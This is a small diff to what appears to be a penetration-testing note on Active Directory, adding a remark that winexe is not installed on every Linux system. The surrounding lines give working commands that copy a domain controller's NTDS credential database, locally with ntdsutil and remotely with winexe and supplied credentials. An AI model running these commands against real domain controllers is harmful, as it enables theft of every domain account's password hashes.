@@ -4,7 +4,7 @@ From a privileged cmd.exe on the Domain Controller, run:
 ```
 ntdsutil "ac i ntds" "ifm" "create full c:\temp\robb" q q
 ```
-Or you can directly run this from your linux:
+Or you can directly run this from your linux (`winexe` is not preinstalled on every Linux distribution):
 ```
 winexe -U <USER>%<PASSWORD> //<DC_IP> 'cmd.exe /c ntdsutil "ac i ntds" "ifm" "create full c:\temp\robb" q q'
 ```
